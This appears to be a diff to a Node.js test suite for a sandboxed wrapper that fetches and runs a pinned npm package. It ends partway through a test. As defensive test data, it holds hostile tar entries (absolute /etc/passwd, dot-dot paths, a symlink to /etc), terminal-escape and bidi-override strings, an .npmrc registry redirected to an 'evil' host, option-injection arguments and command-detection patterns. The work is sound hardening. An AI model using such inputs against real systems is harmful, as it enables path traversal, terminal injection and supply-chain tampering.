@@ -2,7 +2,7 @@
 // No network: npm is a stub that copies a fixture tarball built here.
 import { test } from "node:test";
 import assert from "node:assert/strict";
-import { spawnSync } from "node:child_process";
+import { spawn, spawnSync } from "node:child_process";
 import {
   chmodSync, existsSync, lstatSync, mkdirSync, mkdtempSync, readFileSync, readdirSync, readlinkSync, realpathSync, renameSync, rmSync,
   statSync, symlinkSync, utimesSync, writeFileSync,
@@ -82,6 +82,11 @@ if (process.argv.includes("upstream")) {
   process.stderr.write("run: npx modern-web-guidance@latest set-allow-origin-trials\\n");
   process.exit(1);
 }
+if (process.argv.includes("slow")) await new Promise((r) => setTimeout(r, 20000));
+if (process.argv.includes("flood")) {
+  const chunk = "z".repeat(65536);
+  for (;;) process.stdout.write(chunk);
+}
 if (process.argv.includes("bigfail")) {
   process.stdout.write("y".repeat(300000) + "END\\n");
   process.exit(1);
@@ -133,7 +138,7 @@ const quiet = { log: () => {} };
 
 // ---------- manifest ----------
 
-test("the real manifest is valid and the pinned release was at least 14 days old when reviewed", () => {
+test("the real manifest is valid and the pinned release was at least 14 days old when reviewed", async () => {
   const m = wg.loadManifest();
   assert.equal(m.package, "modern-web-guidance");
   assert.match(m.version, /^\d+\.\d+\.\d+$/);
@@ -142,7 +147,7 @@ test("the real manifest is valid and the pinned release was at least 14 days old
   assert.equal(m.license, "Apache-2.0");
 });
 
-test("loadManifest refuses anything that is not an exact, hashed pin", () => {
+test("loadManifest refuses anything that is not an exact, hashed pin", async () => {
   const repo = mkdtempSync(join(tmpdir(), "studio-wg-repo-"));
   mkdirSync(join(repo, "config"));
   const good = manifestFor(fixtureTgz());
@@ -162,7 +167,7 @@ test("loadManifest refuses anything that is not an exact, hashed pin", () => {
 
 // ---------- tar reader ----------
 
-test("parseTar reads regular files under package/ (ustar prefix and pax path too)", () => {
+test("parseTar reads regular files under package/ (ustar prefix and pax path too)", async () => {
   const files = wg.parseTar(tar(
     entry("package/", "", { type: "5" }),
     entry("package/a.txt", "A"),
@@ -176,7 +181,7 @@ test("parseTar reads regular files under package/ (ustar prefix and pax path too
   assert.equal(files[1].data.toString(), "B");
 });
 
-test("parseTar refuses hostile entries", () => {
+test("parseTar refuses hostile entries", async () => {
   const cases = {
     "absolute path": entry("/etc/passwd", "x"),
     "dot-dot": entry("package/../../evil", "x"),
@@ -214,7 +219,7 @@ test("parseTar refuses hostile entries", () => {
 
 // ---------- verify before unpack ----------
 
-test("an integrity mismatch is refused before anything is decompressed or written", () => {
+test("an integrity mismatch is refused before anything is decompressed or written", async () => {
   const sb = sandbox();
   const m = manifestFor(fixtureTgz());
   const stage = join(sb.dir, "stage");
@@ -224,7 +229,7 @@ test("an integrity mismatch is refused before anything is decompressed or writte
   assert.deepEqual(readdirSync(stage), []);
 });
 
-test("files that do not match the committed tree hash are refused before anything is written", () => {
+test("files that do not match the committed tree hash are refused before anything is written", async () => {
   const sb = sandbox();
   const tgz = readFileSync(sb.tgzFile);
   const stage = join(sb.dir, "stage");
@@ -233,7 +238,7 @@ test("files that do not match the committed tree hash are refused before anythin
   assert.deepEqual(readdirSync(stage), []);
 });
 
-test("a folder planted in the cache with a forged marker never verifies, and is replaced on the next run", () => {
+test("a folder planted in the cache with a forged marker never verifies, and is replaced on the next run", async () => {
   const sb = sandbox();
   const m = manifestFor(readFileSync(sb.tgzFile));
   const tool = wg.ensureToolDir(sb.env);
@@ -249,17 +254,17 @@ test("a folder planted in the cache with a forged marker never verifies, and is 
   assert.equal(wg.inspectInstall(m, tool).state, "ok");
 });
 
-test("review-hash prints the integrity and tree of a tarball under review", () => {
+test("review-hash prints the integrity and tree of a tarball under review", async () => {
   const sb = sandbox();
   const o = { out: "", err: "" };
   const io = { out: { write: (x) => (o.out += x) }, err: { write: (x) => (o.err += x) } };
-  assert.equal(wg.main(["review-hash", sb.tgzFile], io), 0);
+  assert.equal(await wg.main(["review-hash", sb.tgzFile], io), 0);
   const tgz = readFileSync(sb.tgzFile);
   assert.equal(o.out, `integrity ${wg.sri(tgz)}\ntree ${treeOf(tgz)}\nfiles 3\n`);
-  assert.equal(wg.main(["review-hash"], io), 2);
+  assert.equal(await wg.main(["review-hash"], io), 2);
 });
 
-test("a hostile tarball whose hash matches is still refused, with nothing unpacked", () => {
+test("a hostile tarball whose hash matches is still refused, with nothing unpacked", async () => {
   const sb = sandbox();
   const hostile = gzipSync(tar(entry(`package/${ENTRY}`, "x"), entry("package/evil", "", { type: "2", linkname: "/etc" })));
   const stage = join(sb.dir, "stage");
@@ -274,7 +279,7 @@ test("a hostile tarball whose hash matches is still refused, with nothing unpack
 
 // ---------- fetch ----------
 
-test("fetch runs npm pack pinned, scripts off, fixed registry, clean cwd and a scrubbed environment", () => {
+test("fetch runs npm pack pinned, scripts off, fixed registry, clean cwd and a scrubbed environment", async () => {
   const sb = sandbox();
   const m = manifestFor(readFileSync(sb.tgzFile));
   const vdir = wg.ensureInstalled(m, { env: sb.env, npm: sb.npm, ...quiet });
@@ -295,7 +300,7 @@ test("fetch runs npm pack pinned, scripts off, fixed registry, clean cwd and a s
   assert.equal(statSync(join(sb.state, "cache", "modern-web-guidance")).mode & 0o777, 0o700);
 });
 
-test("the cache is reused without npm, and a changed file triggers a clean re-fetch", () => {
+test("the cache is reused without npm, and a changed file triggers a clean re-fetch", async () => {
   const sb = sandbox();
   const m = manifestFor(readFileSync(sb.tgzFile));
   wg.ensureInstalled(m, { env: sb.env, npm: sb.npm, ...quiet });
@@ -323,7 +328,7 @@ test("the cache is reused without npm, and a changed file triggers a clean re-fe
   assert.match(wg.inspectInstall(m, tool).reason, /not the pinned one/);
 });
 
-test("a manifest bump fetches the new version and prunes the old one", () => {
+test("a manifest bump fetches the new version and prunes the old one", async () => {
   const sb = sandbox();
   const old = manifestFor(readFileSync(sb.tgzFile));
   wg.ensureInstalled(old, { env: sb.env, npm: sb.npm, ...quiet });
@@ -337,7 +342,7 @@ test("a manifest bump fetches the new version and prunes the old one", () => {
   assert.deepEqual(readdirSync(tool).sort(), [wg.versionDirName(bumped)]);
 });
 
-test("prune removes stale fetch leftovers and day-old output, and leaves other names alone", () => {
+test("prune removes stale fetch leftovers and day-old output, and leaves other names alone", async () => {
   const sb = sandbox();
   const m = manifestFor(readFileSync(sb.tgzFile));
   wg.ensureInstalled(m, { env: sb.env, npm: sb.npm, ...quiet });
@@ -356,7 +361,7 @@ test("prune removes stale fetch leftovers and day-old output, and leaves other n
   assert.deepEqual(readdirSync(join(tool, "output")), ["new.txt"]);
 });
 
-test("fetch failures give clear errors: offline, npm missing, odd npm output", () => {
+test("fetch failures give clear errors: offline, npm missing, odd npm output", async () => {
   const sb = sandbox();
   const m = manifestFor(readFileSync(sb.tgzFile));
   writeFileSync(join(sb.dir, "npm-fail"), "");
@@ -379,7 +384,7 @@ test("fetch failures give clear errors: offline, npm missing, odd npm output", (
   assert.deepEqual(readdirSync(join(sb.state, "cache", "modern-web-guidance")), []);
 });
 
-test("the cache directory must be a real, private directory", () => {
+test("the cache directory must be a real, private directory", async () => {
   const sb = sandbox();
   const m = manifestFor(readFileSync(sb.tgzFile));
   mkdirSync(join(sb.state, "cache"), { recursive: true, mode: 0o700 });
@@ -404,7 +409,7 @@ test("the cache directory must be a real, private directory", () => {
 
 // ---------- arguments ----------
 
-test("cliArgs passes only search, retrieve and list, with user values after -- or in one --category=", () => {
+test("cliArgs passes only search, retrieve and list, with user values after -- or in one --category=", async () => {
   assert.deepEqual(wg.cliArgs(["search", "light dismiss dialog"]), ["search", "--", "light dismiss dialog"]);
   assert.deepEqual(wg.cliArgs(["search", "light", "dismiss", "dialog"]), ["search", "--", "light dismiss dialog"]);
   assert.deepEqual(wg.cliArgs(["search", "fenêtre modale"]), ["search", "--", "fenêtre modale"]);
@@ -417,7 +422,7 @@ test("cliArgs passes only search, retrieve and list, with user values after -- o
   assert.deepEqual(wg.cliArgs(["list", "--category=forms"]), ["list", "--category=forms"]);
 });
 
-test("cliArgs refuses option injection, odd characters, long input and unknown commands", () => {
+test("cliArgs refuses option injection, odd characters, long input and unknown commands", async () => {
   const bad = [
     [], ["install"], ["legacy-scan", "."], ["update"], ["set-allow-origin-trials"], ["uninstall"], ["--version"], ["SEARCH", "x"],
     ["search"], ["search", "-h"], ["search", "--skill-version", "x"], ["search", "--telemetry=true"], ["search", "q", "--", "x"],
@@ -435,14 +440,14 @@ test("cliArgs refuses option injection, odd characters, long input and unknown c
 
 // ---------- output ----------
 
-test("clean strips terminal escapes, control characters and bidi overrides, keeping text, tabs and newlines", () => {
+test("clean strips terminal escapes, control characters and bidi overrides, keeping text, tabs and newlines", async () => {
   const dirty = "a\u001b[31mred\u001b[0m b\u001b]0;title\u0007c\u001b]8;;http://x\u001b\\link\u001b]8;;\u001b\\ d\u009b2J e\u001bPdcs\u001b\\f\u001b7g\r\n\th\u202eevil\u0000\u0008";
   assert.equal(wg.clean(dirty), "ared bclink d efg\n\thevil");
   assert.equal(wg.clean("plain\ttext\n"), "plain\ttext\n");
   assert.equal(wg.clean("a\u009b31mb\u001b]52;c;ZXZp\u009cc\u009d0;t\u0007d"), "abcd");
 });
 
-test("capOutput passes short output through and saves long output to a private file", () => {
+test("capOutput passes short output through and saves long output to a private file", async () => {
   const sb = sandbox();
   const tool = wg.ensureToolDir({ STUDIO_STATE_DIR: sb.state });
   assert.equal(wg.capOutput("short\n", tool, "search"), "short\n");
@@ -459,11 +464,11 @@ test("capOutput passes short output through and saves long output to a private f
 
 // ---------- running ----------
 
-test("the CLI runs sandboxed: own directory only, no writes, processes or eval, telemetry off, plain argv", () => {
+test("the CLI runs sandboxed: own directory only, no writes, processes or eval, telemetry off, plain argv", async () => {
   const sb = sandbox();
   const m = manifestFor(readFileSync(sb.tgzFile));
   const vdir = wg.ensureInstalled(m, { env: sb.env, npm: sb.npm, ...quiet });
-  const r = wg.runCli(vdir, m, ["search", "--", "light dismiss dialog"]);
+  const r = await wg.runCli(vdir, m, ["search", "--", "light dismiss dialog"]);
   assert.equal(r.status, 0);
   assert.doesNotMatch(r.stdout, /\u001b/);
   const got = JSON.parse(r.stdout);
@@ -478,19 +483,19 @@ test("the CLI runs sandboxed: own directory only, no writes, processes or eval, 
   assert.notEqual(got.evalCode, "allowed");
   // Node 25+ governs the network in the permission model; Node 24 does not (its child-process denial still holds).
   if (process.allowedNodeEnvironmentFlags.has("--allow-net")) assert.equal(got.net, "ERR_ACCESS_DENIED");
-  assert.equal(wg.runCli(vdir, m, ["fail"]).status, 1);
+  assert.equal((await wg.runCli(vdir, m, ["fail"])).status, 1);
 });
 
-test("runCli reports a timeout", () => {
+test("runCli reports a timeout", async () => {
   const slow = gzipSync(tar(entry(`package/${ENTRY}`, "setTimeout(() => {}, 10000);")));
   const sb = sandbox(slow);
   const m = manifestFor(slow);
   const vdir = wg.ensureInstalled(m, { env: sb.env, npm: sb.npm, ...quiet });
-  assert.throws(() => wg.runCli(vdir, m, ["list"], { timeoutMs: 300 }), /longer than/);
-  assert.throws(() => wg.runCli(vdir, m, ["list"], { node: join(sb.dir, "no-node") }), /cannot run/);
+  await assert.rejects(() => wg.runCli(vdir, m, ["list"], { timeoutMs: 300 }), /longer than/);
+  await assert.rejects(() => wg.runCli(vdir, m, ["list"], { node: join(sb.dir, "no-node") }), /cannot run/);
 });
 
-test("main: usage, fetch, run with capped and cleaned output, stack frames dropped", () => {
+test("main: usage, fetch, run with capped and cleaned output, stack frames dropped", async () => {
   const sb = sandbox();
   const repo = mkdtempSync(join(tmpdir(), "studio-wg-repo-"));
   mkdirSync(join(repo, "config"));
@@ -500,30 +505,30 @@ test("main: usage, fetch, run with capped and cleaned output, stack frames dropp
     return { o, out: { write: (s) => (o.out += s) }, err: { write: (s) => (o.err += s) } };
   };
   let s = io();
-  assert.equal(wg.main(["help"], { ...s, env: sb.env, repo, npm: sb.npm }), 0);
+  assert.equal(await wg.main(["help"], { ...s, env: sb.env, repo, npm: sb.npm }), 0);
   assert.match(s.o.out, /Usage: studio web-guidance/);
   s = io();
-  assert.equal(wg.main(["bogus"], { ...s, env: sb.env, repo, npm: sb.npm }), 2);
+  assert.equal(await wg.main(["bogus"], { ...s, env: sb.env, repo, npm: sb.npm }), 2);
   assert.match(s.o.err, /unknown command/);
   assert.equal(sb.calls(), 0, "a usage error never fetches");
   s = io();
-  assert.equal(wg.main(["fetch", "extra"], { ...s, env: sb.env, repo, npm: sb.npm }), 2);
+  assert.equal(await wg.main(["fetch", "extra"], { ...s, env: sb.env, repo, npm: sb.npm }), 2);
   s = io();
-  assert.equal(wg.main(["fetch"], { ...s, env: sb.env, repo, npm: sb.npm }), 0);
+  assert.equal(await wg.main(["fetch"], { ...s, env: sb.env, repo, npm: sb.npm }), 0);
   assert.match(s.o.out, /^ok {6}Modern Web Guidance 9\.9\.9 verified/);
   assert.match(s.o.err, /fetching Modern Web Guidance 9\.9\.9/);
   s = io();
-  assert.equal(wg.main(["search", "big"], { ...s, env: sb.env, repo, npm: sb.npm }), 0);
+  assert.equal(await wg.main(["search", "big"], { ...s, env: sb.env, repo, npm: sb.npm }), 0);
   assert.match(s.o.out, /output cut at 32768 of \d+ bytes/);
   assert.doesNotMatch(s.o.out, /\u001b/);
   assert.equal(s.o.err, "note\n");
   s = io();
-  assert.equal(wg.main(["retrieve", "fail"], { ...s, env: sb.env, repo, npm: sb.npm }), 1);
+  assert.equal(await wg.main(["retrieve", "fail"], { ...s, env: sb.env, repo, npm: sb.npm }), 1);
   s = io();
-  assert.equal(wg.main(["list"], { ...s, env: { ...sb.env, STUDIO_STATE_DIR: "" }, repo, npm: sb.npm }), 1);
+  assert.equal(await wg.main(["list"], { ...s, env: { ...sb.env, STUDIO_STATE_DIR: "" }, repo, npm: sb.npm }), 1);
   assert.match(s.o.err, /STUDIO_STATE_DIR/);
   s = io();
-  assert.equal(wg.main(["check", join(sb.dir, "claude")], { ...s, env: { ...sb.env, HOME: sb.dir }, repo }), 0);
+  assert.equal(await wg.main(["check", join(sb.dir, "claude")], { ...s, env: { ...sb.env, HOME: sb.dir }, repo }), 0);
   assert.deepEqual(s.o.out.split("\n").filter(Boolean).map((l) => l.split(" ")[0]), ["status", "title", "fix", "manual", "detail"]);
 });
 
@@ -538,7 +543,7 @@ function doctorRepo(tgz) {
   return repo;
 }
 
-test("check: pass, not fetched, not linked, mismatch, and every kind of upstream install", () => {
+test("check: pass, not fetched, not linked, mismatch, and every kind of upstream install", async () => {
   const sb = sandbox();
   const tgz = readFileSync(sb.tgzFile);
   const repo = doctorRepo(tgz);
@@ -619,7 +624,7 @@ function studioHome() {
   return { home, run };
 }
 
-test("studio link places the skill folder link, is idempotent, and never moves a foreign skill folder", () => {
+test("studio link places the skill folder link, is idempotent, and never moves a foreign skill folder", async () => {
   const { home, run } = studioHome();
   let r = run("link");
   assert.equal(r.status, 0, r.stderr);
@@ -640,7 +645,7 @@ test("studio link places the skill folder link, is idempotent, and never moves a
   assert.equal(r.status, 0);
 });
 
-test("studio web-guidance refuses bad input before fetching and is listed in help", () => {
+test("studio web-guidance refuses bad input before fetching and is listed in help", async () => {
   const { home, run } = studioHome();
   for (const args of [["install"], ["search", "--skill-version", "x"], ["retrieve", "../x"], []]) {
     const r = run("web-guidance", ...args);
@@ -656,23 +661,25 @@ test("studio web-guidance refuses bad input before fetching and is listed in hel
 const UPSTREAM_RE = /modern-web-guidance@/;
 const NPX_RE = /\b(npx|pnpx|bunx|npm|pnpm|yarn|bun)\b[^\n`]{0,200}modern-web-guidance/i;
 
-test("rewriteInvocations turns upstream commands into studio commands or non-runnable text", () => {
+test("rewriteInvocations turns upstream commands into studio commands or non-runnable text", async () => {
   const cases = [
-    ['see `x` (via `npx -y modern-web-guidance@latest retrieve "position-aware-tooltips"`) for', 'see `x` (via `studio web-guidance retrieve "position-aware-tooltips"`) for'],
-    ['npx -y modern-web-guidance@latest search "<query>" --skill-version 2026_12_03-43a3eefc', 'studio web-guidance search "<query>"'],
+    ['see `x` (via `npx -y modern-web-guidance@latest retrieve "position-aware-tooltips"`) for', "see `x` (via `studio web-guidance retrieve position-aware-tooltips`) for"],
+    ['npx -y modern-web-guidance@latest search "light dismiss dialog" --skill-version 2026_12_03-43a3eefc', 'studio web-guidance search "light dismiss dialog"'],
+    ['npx -y modern-web-guidance@latest search "<query>" --skill-version 2026_12_03-43a3eefc', wg.NOT_HERE],
     ["pnpx modern-web-guidance@latest list --categories --telemetry=false", "studio web-guidance list --categories"],
-    ["npx modern-web-guidance list -c forms ;", "studio web-guidance list -c forms ;"],
+    ["npx modern-web-guidance list -c forms ;", `${wg.NOT_HERE} ;`],
+    ["npx modern-web-guidance list --category=forms", "studio web-guidance list -c forms"],
     ["bunx modern-web-guidance@1.0.5 retrieve a,b  )", "studio web-guidance retrieve a,b  )"],
     ["> npx modern-web-guidance@latest set-allow-origin-trials", `> ${wg.NOT_HERE}`],
     ["npx -y modern-web-guidance@latest install", wg.NOT_HERE],
     ["npx -y modern-web-guidance@latest legacy-scan . --json", wg.NOT_HERE],
     ["npx skills add GoogleChrome/modern-web-guidance --skill x", wg.NOT_HERE],
-    ["npm exec modern-web-guidance@latest -- search x", `${wg.NOT_HERE}`],
+    ["npm exec modern-web-guidance@latest -- search x", 'studio web-guidance search "x"'],
     ["/plugin install modern-web-guidance@googlechrome", `/plugin install ${wg.NOT_HERE}`],
     ["allowlist `npx -y modern-web-guidance@latest *` only", `allowlist \`${wg.NOT_HERE}\` only`],
     ["The modern-web-guidance skill and Modern Web Guidance prose stay.", "The modern-web-guidance skill and Modern Web Guidance prose stay."],
     ["run `npx prettier` then `npm test`", "run `npx prettier` then `npm test`"],
-    ["xnpx modern-web-guidance@latest retrieve a", `xnpx ${wg.NOT_HERE} retrieve a`],
+    ["xnpx modern-web-guidance@latest retrieve a", "xnpx studio web-guidance retrieve a"],
     ["npx 'unterminated modern-web-guidance@latest retrieve a", wg.NOT_HERE],
     [`npx ${"a ".repeat(300)}modern-web-guidance@latest retrieve a`, null],
     ["NPX modern-web-guidance retrieve a", "studio web-guidance retrieve a"],
@@ -680,11 +687,11 @@ test("rewriteInvocations turns upstream commands into studio commands or non-run
     ["npm install modern-web-guidance", wg.NOT_HERE],
     ["npm i -g modern-web-guidance@1.0.5", wg.NOT_HERE],
     ["pnpm add modern-web-guidance", wg.NOT_HERE],
-    ["yarn dlx modern-web-guidance search x", "studio web-guidance search x"],
+    ["yarn dlx modern-web-guidance search x", 'studio web-guidance search "x"'],
     ["bun x modern-web-guidance list", "studio web-guidance list"],
     ["npx\tmodern-web-guidance@latest retrieve a", "studio web-guidance retrieve a"],
-    ['npx -y "modern-web-guidance@latest" retrieve a', wg.NOT_HERE],
-    ["npm test && npx modern-web-guidance@latest search x", "npm test && studio web-guidance search x"],
+    ['npx -y "modern-web-guidance@latest" retrieve a', "studio web-guidance retrieve a"],
+    ["npm test && npx modern-web-guidance@latest search x", 'npm test && studio web-guidance search "x"'],
   ];
   for (const [input, want] of cases) {
     const got = wg.rewriteInvocations(input);
@@ -695,7 +702,7 @@ test("rewriteInvocations turns upstream commands into studio commands or non-run
   assert.equal(wg.rewriteInvocations("no package here, npx x"), "no package here, npx x");
 });
 
-test("rewriteInvocations runs in linear time on hostile 1 MB inputs", () => {
+test("rewriteInvocations runs in linear time on hostile 1 MB inputs", async () => {
   const MB = 1024 * 1024;
   const fill = (unit) => unit.repeat(Math.ceil(MB / unit.length)).slice(0, MB);
   const inputs = {
@@ -706,10 +713,15 @@ test("rewriteInvocations runs in linear time on hostile 1 MB inputs", () => {
     commands: fill('npx -y modern-web-guidance@latest retrieve "a" '),
     nearMiss: fill("npx modern-web-guidanc "),
     oneLine: "npx " + "a".repeat(MB) + " modern-web-guidance",
+    bare: fill("modern-web-guidance list "),
+    continuations: fill("npx \\\n"),
+    hidden: fill("npx \u200b"),
+    osc: fill("\u001b]"),
+    c1: fill("\u009d"),
   };
   for (const [what, text] of Object.entries(inputs)) {
     const t = performance.now();
-    const out = wg.rewriteInvocations(text);
+    const out = wg.safeText(text);
     const ms = performance.now() - t;
     assert.ok(ms < 2000, `${what} took ${ms.toFixed(0)} ms`);
     assert.doesNotMatch(out.slice(0, 4096), UPSTREAM_RE, what);
@@ -717,25 +729,25 @@ test("rewriteInvocations runs in linear time on hostile 1 MB inputs", () => {
   }
 });
 
-test("clean removes zero-width, tag and other default-ignorable characters", () => {
+test("clean removes zero-width, tag and other default-ignorable characters", async () => {
   assert.equal(wg.clean("a\u200bb\u200cc\u200dd\u2060e\u2061f\u2064g\ufeffh\u{E0041}\u{E007F}i\u00adj\u034fk\ufe0fl"), "abcdefghijkl");
   assert.equal(wg.clean("a\u2028b\u2029c"), "a\nb\nc");
   assert.equal(wg.clean("é ü ñ 日本 \u{1F600}"), "é ü ñ 日本 \u{1F600}");
 });
 
-test("every output channel is rewritten: stdout, stderr and the overflow file; output is complete after an immediate exit", () => {
+test("every output channel is rewritten: stdout, stderr and the overflow file; output is complete after an immediate exit", async () => {
   const sb = sandbox();
   const repo = mkdtempSync(join(tmpdir(), "studio-wg-repo-"));
   mkdirSync(join(repo, "config"));
   writeFileSync(join(repo, "config/agent-tools.json"), JSON.stringify({ "modern-web-guidance": manifestFor(readFileSync(sb.tgzFile)) }));
   const o = { out: "", err: "" };
   const io = { out: { write: (x) => (o.out += x) }, err: { write: (x) => (o.err += x) } };
-  assert.equal(wg.main(["search", "upstream"], { ...io, env: sb.env, repo, npm: sb.npm }), 1);
+  assert.equal(await wg.main(["search", "upstream"], { ...io, env: sb.env, repo, npm: sb.npm }), 1);
   for (const text of [o.out, o.err]) {
     assert.doesNotMatch(text, UPSTREAM_RE);
     assert.doesNotMatch(text, NPX_RE);
   }
-  assert.match(o.out, /studio web-guidance retrieve "a"/);
+  assert.match(o.out, /studio web-guidance retrieve a`/);
   assert.match(o.err, /run: \(not available in this harness\)/);
   const file = /full output is in (\S+) - read/.exec(o.out)[1];
   const full = readFileSync(file, "utf8");
@@ -744,17 +756,17 @@ test("every output channel is rewritten: stdout, stderr and the overflow file; o
   // 300 KB written right before process.exit(1): nothing is lost.
   const m = wg.loadManifest(repo);
   const vdir = wg.ensureInstalled(m, { env: sb.env, npm: sb.npm, ...quiet });
-  const r = wg.runCli(vdir, m, ["search", "--", "bigfail"]);
+  const r = await wg.runCli(vdir, m, ["search", "--", "bigfail"]);
   assert.equal(r.status, 1);
   assert.equal(r.stdout, `${"y".repeat(300000)}END\n`);
   assert.deepEqual(readdirSync(dirname(vdir)).filter((n) => n.startsWith(".run-")), [], "run folders are removed");
 });
 
-test("runCli refuses on a Node whose permission model cannot block the network", () => {
+test("runCli refuses on a Node whose permission model cannot block the network", async () => {
   const sb = sandbox();
   const m = manifestFor(readFileSync(sb.tgzFile));
   const vdir = wg.ensureInstalled(m, { env: sb.env, npm: sb.npm, ...quiet });
-  assert.throws(() => wg.runCli(vdir, m, ["list"], { flags: new Set(["--permission"]) }), /Node 25 or later is needed\. Fix: brew upgrade node/);
+  await assert.rejects(() => wg.runCli(vdir, m, ["list"], { flags: new Set(["--permission"]) }), /Node 25 or later is needed\. Fix: brew upgrade node/);
   assert.equal(wg.sandboxProblem(new Set(["--permission", "--allow-net"])), "");
   assert.match(wg.sandboxProblem(new Set(), "v24.1.0"), /Node v24\.1\.0 cannot keep/);
   const repo = doctorRepo(readFileSync(sb.tgzFile));
@@ -764,7 +776,7 @@ test("runCli refuses on a Node whose permission model cannot block the network",
   assert.equal(r.fix, "brew upgrade node");
 });
 
-test("the state folder and every level below it must be private, in the run path and in doctor", () => {
+test("the state folder and every level below it must be private, in the run path and in doctor", async () => {
   const sb = sandbox();
   const m = manifestFor(readFileSync(sb.tgzFile));
   mkdirSync(sb.state, { mode: 0o700 });
@@ -800,7 +812,7 @@ test("the state folder and every level below it must be private, in the run path
   assert.equal(wg.inspectInstall(m, tool).state, "ok");
 });
 
-test("only the expected entries may sit in the version folder", () => {
+test("only the expected entries may sit in the version folder", async () => {
   const sb = sandbox();
   const m = manifestFor(readFileSync(sb.tgzFile));
   const vdir = wg.ensureInstalled(m, { env: sb.env, npm: sb.npm, ...quiet });
@@ -825,7 +837,7 @@ test("only the expected entries may sit in the version folder", () => {
   assert.equal(wg.inspectInstall(m, tool).state, "ok");
 });
 
-test("npm runs in a folder with its own package.json, so an .npmrc above it is not read", () => {
+test("npm runs in a folder with its own package.json, so an .npmrc above it is not read", async () => {
   const sb = sandbox();
   const tmp = join(sb.state, "x");
   mkdirSync(tmp, { recursive: true });
@@ -846,7 +858,7 @@ test("npm runs in a folder with its own package.json, so an .npmrc above it is n
   assert.equal(get(bare), "http://evil.invalid/");
 });
 
-test("paths that differ only in case are refused, and an unpack collision is a clean error", () => {
+test("paths that differ only in case are refused, and an unpack collision is a clean error", async () => {
   assert.throws(() => wg.parseTar(tar(entry("package/A.mjs", "1"), entry("package/a.mjs", "2"))), /only in case/);
   const sb = sandbox();
   const tgz = readFileSync(sb.tgzFile);
@@ -857,7 +869,7 @@ test("paths that differ only in case are refused, and an unpack collision is a c
 
 // Against the real pinned package, when its cache is present (no network here): every guide id, retrieved, never
 // tells the agent to run the upstream package.
-test("real package: retrieving every guide never shows an upstream command", (t) => {
+test("real package: retrieving every guide never shows an upstream command", async (t) => {
   const m = wg.loadManifest();
   const state = process.env.STUDIO_WEB_GUIDANCE_TEST_STATE || join(process.env.HOME ?? "", ".local", "state", "studio");
   let tool;
@@ -872,14 +884,14 @@ test("real package: retrieving every guide never shows an upstream command", (t)
     t.skip(`pinned package not cached in ${state}`);
     return;
   }
-  const list = wg.runCli(st.dir, m, ["list"]);
+  const list = await wg.runCli(st.dir, m, ["list"]);
   assert.equal(list.status, 0);
   const ids = JSON.parse(list.stdout).map((g) => g.id);
   assert.ok(ids.length > 100);
   let checked = 0;
   for (let i = 0; i < ids.length; i += wg.LIMITS.ids) {
     const batch = ids.slice(i, i + wg.LIMITS.ids);
-    const r = wg.runCli(st.dir, m, wg.cliArgs(["retrieve", batch.join(",")]));
+    const r = await wg.runCli(st.dir, m, wg.cliArgs(["retrieve", batch.join(",")]));
     for (const text of [r.stdout, r.stderr]) {
       assert.doesNotMatch(text, UPSTREAM_RE, batch.join(","));
       assert.doesNotMatch(text, NPX_RE, batch.join(","));
@@ -888,4 +900,154 @@ test("real package: retrieving every guide never shows an upstream command", (t)
   }
   process.stdout.write(`# real package: ${ids.length} ids listed, ${checked} retrieved or gated, no upstream commands\n`);
   assert.equal(checked, ids.length);
+});
+
+// ---------- closing round: evasion forms, validated arguments, run cleanup, bounded escapes, allow rules ----------
+
+const leaks = (text) => /modern-web-guidance@/i.test(text) || /(^|[\s`"'(;|&<>/=])(npx|pnpx|bunx|npm|pnpm|yarn|bun)[\s\\][^\n`]{0,600}modern-web-guidance/i.test(text)
+  || /(^|[\s`"'(;|&<>/=])modern-web-guidance[ \t]+(search|retrieve|list|install|uninstall|update|legacy-scan|set-[a-z-]+)\b/i.test(text);
+
+test("evasion forms: case, paths, line continuations, quotes, prefixes, bare binary, hidden characters, long commands", async () => {
+  const N = wg.NOT_HERE;
+  const cases = [
+    ["NPX -y Modern-Web-Guidance@latest retrieve x", "studio web-guidance retrieve x"],
+    ["npx -y MODERN-WEB-GUIDANCE retrieve x", "studio web-guidance retrieve x"],
+    ["npx -y \\\n  modern-web-guidance@latest retrieve x", "studio web-guidance retrieve x"],
+    ["npm exec -- modern-web-guidance retrieve x", "studio web-guidance retrieve x"],
+    ["npx --yes -- modern-web-guidance retrieve x", "studio web-guidance retrieve x"],
+    ["/usr/local/bin/npx modern-web-guidance install", N],
+    ["./node_modules/.bin/npx modern-web-guidance retrieve x", "studio web-guidance retrieve x"],
+    ["run x/npx modern-web-guidance install now", `run ${N}`],
+    ["corepack npx modern-web-guidance install", `corepack ${N}`],
+    ["npx --package=modern-web-guidance mwg retrieve x", N],
+    ["npx -p modern-web-guidance modern-web-guidance retrieve x", N],
+    ["npm i -g modern-web-guidance && modern-web-guidance retrieve x", `${N} && studio web-guidance retrieve x`],
+    ["npm i -g modern-web-guidance\nmodern-web-guidance install", `${N}\n${N}`],
+    ["modern-web-guidance retrieve x", "studio web-guidance retrieve x"],
+    ["Modern-Web-Guidance --help", N],
+    ["modern-web-guidance install --update", N],
+    ["The modern-web-guidance skill is pinned.", "The modern-web-guidance skill is pinned."],
+    ["npx github:GoogleChrome/modern-web-guidance retrieve x", N],
+    ["npx git+https://github.com/GoogleChrome/modern-web-guidance.git install", N],
+    ["npx modern-web-guidance-src install", N],
+    ["npx @googlechrome/modern-web-guidance install", N],
+    ["```sh\nnpx -y \\\nmodern-web-guidance@latest install\n```", `\`\`\`sh\n${N}\n\`\`\``],
+    ["```sh\nnpx -y\nmodern-web-guidance install\n```", `\`\`\`sh\nnpx -y\n${N}\n\`\`\``],
+    [`npx ${" ".repeat(450)}modern-web-guidance@latest install`, N],
+    [`npx ${"a ".repeat(220)}modern-web-guidance retrieve x`, N],
+    [`npx --yes ${"-y ".repeat(140)}modern-web-guidance retrieve x`, N],
+    ["npx\u00a0modern-web-guidance install", N],
+    ["npx\u3000modern-web-guidance retrieve x", "studio web-guidance retrieve x"],
+  ];
+  for (const [input, want] of cases) {
+    assert.equal(wg.safeText(input), want, JSON.stringify(input));
+    assert.ok(!leaks(wg.safeText(input)), JSON.stringify(input));
+  }
+  // An invisible character inside a runner command refuses the whole command (cleaning would join the name).
+  for (const hidden of ["npx modern\u00adweb-guidance@latest install", "npx modern\u200bweb-guidance install", "npx mo\u2060dern-web-guidance retrieve x",
+    "npx modern-web-guidance\u{E0041} install", "npx -y modern-web-guid\ufeffance retrieve x"]) {
+    assert.equal(wg.safeText(hidden), N, JSON.stringify(hidden));
+  }
